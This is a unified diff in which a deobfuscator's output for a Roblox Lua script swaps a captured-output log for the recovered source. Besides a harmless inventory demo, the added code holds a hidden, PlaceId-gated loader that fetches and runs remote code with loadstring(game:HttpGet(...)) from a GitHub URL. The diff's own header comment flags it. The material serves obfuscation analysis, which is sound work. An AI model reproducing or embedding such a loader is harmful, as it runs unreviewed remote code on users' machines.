@@ -1,11 +1,8 @@
--- XHider Deobfuscator v2.0.0
--- Method: dynamic execution via lua5.1
+-- luaobfuscator_chaotic_good_mode Deobfuscated
+-- Static lift: 23 XOR-decoded call sites inlined
+-- NOTE: payload contains a PlaceId-gated remote loader:
+--   loadstring(game:HttpGet("<github raw url>"))
+--   (guarded by a PlaceId whitelist; inert outside Roblox)
+--// This file was created by XHider v1.2 [https://discord.gg/hATuHQaQRb]
 
--- Detected mode: luaobfuscator_chaotic_good
--- XHider version: 1.2
--- Captured 2 output lines
-
--- === Captured Output ===
-
--- [1] 'Builderman has received: Sword of Light (Legendary)!'
--- [2] 'Total inventory value for Builderman: 500 gold.'
+local v0=string.char local v1=string.byte local v2=string.sub local v3=bit32 or bit local v4=v3.bxor local v5=table.concat local v6=table.insert local function v7(v3,v8)local v9={}for v5=1,#v3,1 do v6(v9,v0(v4(v1(v2(v3,v5,v5+1)),v1(v2(v8,1+v5%#v8,(1+v5%#v8)+1)))%256))end return v5(v9)end local v0=pcall(function()local v0={[2753915549]=true;[85211729168715]=true,[4442272183]=true;[79091703265657]=true,[7449423635]=true;[100117331123089]=true}if v0[game["PlaceId"]]then(loadstring(game:HttpGet("https://github.com/TlDinhKhoi/Util/raw/refs/heads/main/ThongBao/ApiNoEncodeDuyBeo")))()end end)if not v0 then end local v1={["name"]="Sword of Light",["rarity"]="Legendary";["value"]=500}local function v2(v0)return{["username"]=v0;["level"]=1;["inventory"]={}}end local function v3(v0,v1)table["insert"](v0["inventory"],v1)print(string["format"]("%s has received: %s (%s)!",v0["username"],v1["name"],v1["rarity"]))end local function v4(v0)local v1=0 for v0,v2 in ipairs(v0["inventory"])do v1=v1+v2["value"]end return v1 end local v5=v2("Builderman")v3(v5,v1)local v6=v4(v5)print(string["format"]("Total inventory value for %s: %d gold.",v5["username"],v6))
